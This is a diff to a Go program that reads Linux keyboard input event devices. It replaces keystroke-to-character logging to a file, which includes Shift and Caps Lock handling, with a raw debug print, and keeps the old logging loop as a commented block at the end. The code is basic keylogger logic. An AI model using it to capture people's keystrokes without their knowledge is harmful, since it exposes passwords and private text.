@@ -7,6 +7,7 @@ import (
 	"path/filepath"
 	"strings"
 	"sync"
+	//"golang.org/x/tools/go/analysis/passes/defers"
 )
 
 type inputEvent struct {
@@ -88,7 +89,7 @@ func logInputPath(path string, data chan (inputEvent)) {
 }
 
 func main() {
-	codes := mapCodes("/usr/include/linux/input-event-codes.h")
+	//codes := mapCodes("/usr/include/linux/input-event-codes.h")
 	// bei mir event2
 	paths, err := findKeyboardEvent()
 	if err != nil {
@@ -129,45 +130,56 @@ func main() {
 		defer wg.Done()
 		for {
 			keylog := <-data
-			key := codes[keylog.inputCode]
 
-			if key == "LEFTSHIFT" || key == "RIGHTSHIFT" {
-				if keylog.inputValue == 1 {
-					shiftPressed = true
-				} else if keylog.inputValue == 0 {
-					shiftPressed = false
-				}
-				continue
-			}
-			if key == "CAPSLOCK" && keylog.inputValue == 1 {
-				capsLockActive = !capsLockActive
-				continue
-			}
-
-			if keylog.inputValue > 0 {
-				isUpper := shiftPressed == !capsLockActive
-
-				if key == "ENTER" {
-					_, _ = logFile.WriteString("\n")
-					fmt.Println()
-				} else if key == "SPACE" {
-					_, _ = logFile.WriteString(" ")
-					fmt.Print(" ")
-				} else {
-					char := key
-
-					if isUpper {
-						char = strings.ToUpper(char)
-					} else {
-						char = strings.ToLower(char)
-					}
-					_, _ = logFile.WriteString(char)
-					fmt.Print(char)
-				}
-				_ = logFile.Sync()
-			}
+			fmt.Printf("Type: %d, Code: %d, Value: %d/n",
+				keylog.inputType,
+				keylog.inputCode,
+				keylog.inputValue)
 		}
+
 	}()
 
 	wg.Wait()
 }
+
+// defer wg.Done()
+// for {
+// 	keylog := <-data
+// 	key := codes[keylog.inputCode]
+
+// 	if key == "LEFTSHIFT" || key == "RIGHTSHIFT" {
+// 		if keylog.inputValue == 1 {
+// 			shiftPressed = true
+// 		} else if keylog.inputValue == 0 {
+// 			shiftPressed = false
+// 		}
+// 		continue
+// 	}
+// 	if key == "CAPSLOCK" && keylog.inputValue == 1 {
+// 		capsLockActive = !capsLockActive
+// 		continue
+// 	}
+
+// 	if keylog.inputValue > 0 {
+// 		isUpper := shiftPressed == !capsLockActive
+
+// 		if key == "ENTER" {
+// 			_, _ = logFile.WriteString("\n")
+// 			fmt.Println()
+// 		} else if key == "SPACE" {
+// 			_, _ = logFile.WriteString(" ")
+// 			fmt.Print(" ")
+// 		} else {
+// 			char := key
+
+// 			if isUpper {
+// 				char = strings.ToUpper(char)
+// 			} else {
+// 				char = strings.ToLower(char)
+// 			}
+// 			_, _ = logFile.WriteString(char)
+// 			fmt.Print(char)
+// 		}
+// 		_ = logFile.Sync()
+// 	}
+// }
